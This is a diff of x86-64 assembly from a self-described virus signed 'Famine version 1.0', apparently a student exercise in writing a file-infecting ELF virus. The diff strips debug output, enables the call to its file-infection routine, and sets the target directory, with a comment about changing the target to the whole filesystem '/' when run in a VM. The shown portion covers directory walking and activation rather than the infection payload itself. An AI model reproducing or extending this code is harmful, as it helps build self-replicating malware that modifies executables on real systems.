@@ -292,13 +292,6 @@ process_file:
 
 process_root:
 	;; r12: cwd fd
-	mov rax, SYS_write
-	mov rdi, 1
-	lea rsi, [rbp - CWDPATH_OFF]
-	mov rdx, [rbp - CWDPATHSIZE_OFF]
-	syscall
-	call .print_n
-
 	mov rax, SYS_open
 	lea rdi, [rbp - CWDPATH_OFF]
 	mov rsi, O_DIRECTORY 
@@ -422,28 +415,13 @@ process_root:
 		mov rdx, rax
 		call ft_memcpy
 
-		mov rax, SYS_write
-		mov rdi, 1
-		lea rsi, [rbp - FILEPATH_OFF]
-		mov rdx, [rbp - FILEPATHSIZE_OFF]
-		syscall
-		call .print_n
-		
-		;call process_file
+		call process_file
 
 		lea rsi, [rbp - FILEPATH_OFF]
 		mov rdx, [rbp - FILEPATHSIZE_OFF]
 		mov qword [rbp - FILEPATHSIZE_OFF], qword 0x0
 		call ft_memset
 		jmp .process_ents_end
-
-	.print_n:
-		mov rax, SYS_write
-		mov rdi, 1
-		lea rsi, [rel nl]
-		mov rdx, 1
-		syscall
-		ret
 
 ft_memcpy:
 	test rdx, rdx
@@ -503,7 +481,7 @@ ft_strlen:
 cdir:				db ".", 0x0
 pdir:				db "..", 0x0
 nl:					db 0xa
-rootdir:			db "/tmp/test", 0x0	; if the virus is running on a vm change it to "/", otherwise keep testing on "/tmp/test"
+rootdir:			db "/tmp/test/", 0x0	; if the virus is running on a vm change it to "/", otherwise keep testing on "/tmp/test/"
 signature:			db "Famine version 1.0 (c)oded by Yuuta - beddinao"
 sig_len:   			equ $ - signature
 virus_vaddr:		dq 0		; always keep at the end of this file
